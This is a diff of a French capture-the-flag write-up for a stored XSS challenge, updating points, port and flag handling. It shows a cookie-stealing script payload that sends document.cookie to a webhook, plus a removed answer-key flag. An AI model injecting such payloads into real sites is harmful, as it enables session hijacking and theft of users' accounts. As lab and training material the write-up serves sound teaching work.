@@ -2,9 +2,10 @@
 
 * **Catégorie** : Web - Client-Side
 * **Difficulté** : Intermédiaire (2 / 5)
-* **Points** : 25 pts
+* **Points** : 100 pts
 * **Image Docker** : `ctf/web-xss-stored:1.0`
-* **Flag attendu** : `CTF{st0r3d_xss_c00k13_h1j4ck_succ3ss}`
+* **Port interne** : `8080` (non-root)
+* **Flag** : Dynamique (injecté via la variable d'environnement `FLAG` au démarrage du conteneur)
 
 ---
 
@@ -21,7 +22,7 @@ card.innerHTML = `<div class="comment-body">${c.content}</div>`;
 Un attaquant peut injecter du code JavaScript arbitraire qui s'exécutera dans le navigateur de tout utilisateur (dont l'administrateur / modérateur) consultant la page.
 
 ## 3. Méthodologie d'Exploitation
-1. Découverte de l'onglet **Console d'Écoute (Webhook)** sur `/api/webhook` permettant de recevoir des requêtes HTTP internes sans avoir besoin d'un serveur externe (parfait en environnement isolé / gVisor).
+1. Découverte de l'onglet **Console d'Écoute (Webhook)** sur `/api/webhook` permettant de recevoir des requêtes HTTP internes sans avoir besoin d'un serveur externe (conteneurs isolés sans sortie internet).
 2. Soumission d'un commentaire contenant le payload d'exfiltration :
    ```html
    <script>fetch('/api/webhook?cookie=' + encodeURIComponent(document.cookie))</script>
@@ -30,7 +31,7 @@ Un attaquant peut injecter du code JavaScript arbitraire qui s'exécutera dans l
 4. Consultation des logs du webhook pour extraire le flag.
 5. Exécution du script automatisé `solution.py` :
    ```bash
-   python solution.py http://localhost:80
+   python solution.py http://localhost:8080
    ```
 
 ## 4. Remédiation
